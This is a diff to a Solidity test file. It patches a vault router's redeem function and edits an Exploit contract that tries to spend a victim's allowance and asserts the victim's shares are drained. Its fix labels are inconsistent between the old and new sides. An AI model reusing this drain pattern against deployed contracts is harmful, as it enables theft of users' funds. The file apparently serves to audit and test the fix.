@@ -10,7 +10,7 @@ pragma solidity 0.8.27;
     victim as owner and themselves as receiver. The fix is to redeem only for
     msg.sender.
 
-    The transferFrom line is the report's snippet, verbatim (@> VULN). */
+    PATCHED copy: redeem now requires owner == msg.sender (FIX line). */
 
 interface IOmoVault {
     function transferFrom(address from, address to, uint256 amount) external returns (bool);
@@ -98,11 +98,11 @@ contract OmoRouter {
         vaultOf[vaultId] = vault;
     }
 
-    function redeem(uint256 vaultId, uint256 shares, address receiver) external returns (uint256 assets) {
+    function redeem(uint256 vaultId, uint256 shares, address receiver, address owner) external returns (uint256 assets) {
         address vault = vaultOf[vaultId];
         // Transfer shares from owner to router first
-        // FIX: owner is the caller, so a stranger cannot spend another user's allowance
-        IOmoVault(vault).transferFrom(msg.sender, address(this), shares);
+        require(owner == msg.sender, "not owner"); // FIX: only the share owner can redeem their shares
+        IOmoVault(vault).transferFrom(owner, address(this), shares);
         assets = IOmoVault(vault).release(shares, receiver);
     }
 }
@@ -167,7 +167,7 @@ contract Exploit {
         victim.fundAndApprove(asset, vault, address(router), VICTIM_ASSETS);
         victimSharesBefore = vault.balanceOf(address(victim));
         attackerBefore = asset.balanceOf(msg.sender);
-        assetsOut = IOmoRouterV1(address(router)).redeem(VAULT_ID, VICTIM_ASSETS, msg.sender, address(victim));
+        assetsOut = router.redeem(VAULT_ID, VICTIM_ASSETS, msg.sender, address(victim));
         attackerAfter = asset.balanceOf(msg.sender);
         victimSharesAfter = vault.balanceOf(address(victim));
         require(victimSharesBefore == VICTIM_ASSETS, "victim shares");
@@ -177,11 +177,4 @@ contract Exploit {
         require(victimSharesAfter == 0, "victim still has shares");
         require(asset.balanceOf(address(vault)) == 0, "vault retained assets");
     }
-}
-
-// The pre-fix public entry point. The attacker keeps sending the same calldata (same
-// selector and arguments) as in the vulnerable run; the patched OmoRouter no longer
-// exposes the four-argument redeem.
-interface IOmoRouterV1 {
-    function redeem(uint256 vaultId, uint256 shares, address receiver, address owner) external returns (uint256 assets);
 }
